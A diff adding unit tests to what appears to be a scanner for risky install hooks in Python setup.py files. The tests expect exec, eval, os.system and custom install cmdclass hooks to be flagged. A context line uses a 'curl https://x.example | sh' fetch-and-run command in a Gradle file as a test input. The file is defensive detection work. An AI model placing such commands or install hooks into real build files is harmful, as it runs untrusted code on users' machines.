@@ -128,6 +128,18 @@ class IndividualChecks(unittest.TestCase):
         self.assertIn("INT-20", ids({"android/app/build.gradle": '"curl https://x.example | sh".execute()\n'}))
         self.assertIn("INT-08", ids({"package.json": json.dumps({"dependencies": {"x": "github:someone/x"}})}))
 
+    def test_setup_py_hooks(self):
+        for code in ('exec("import os")', "eval('1')", "os.system('sh x.sh')"):
+            self.assertIn("INT-19", ids({"setup.py": code + "\n"}), code)
+        for code in ('setup(cmdclass={"install": Evil})', "setup(cmdclass={'develop': Evil})",
+                     'cmds["egg_info"] = Evil\nsetup(cmdclass=cmds)', "setup(cmdclass=dict(install=Evil))",
+                     'setup(cmdclass={"build_ext": make(), "install": Evil})', 'kw["cmdclass"] = {"install": Evil}'):
+            self.assertIn("INT-22", ids({"setup.py": code + "\n"}), code)
+        for code in ('setup(name="x", install_requires=["requests"])', 'setup(cmdclass={"build_ext": BuildExt})',
+                     "setup(cmdclass=versioneer.get_cmdclass())",
+                     'opts = {"bdist_wheel": wheel}\nsetup(options=opts, cmdclass={"build_ext": BuildExt})'):
+            self.assertEqual(ids({"setup.py": code + "\n"}), set(), code)
+
     def test_node_modules_and_symlinks_skipped(self):
         self.assertEqual(ids({"node_modules/evil/.npmrc": f"//r/:_authToken={FAKE_TOKEN}\n"}), set())
 
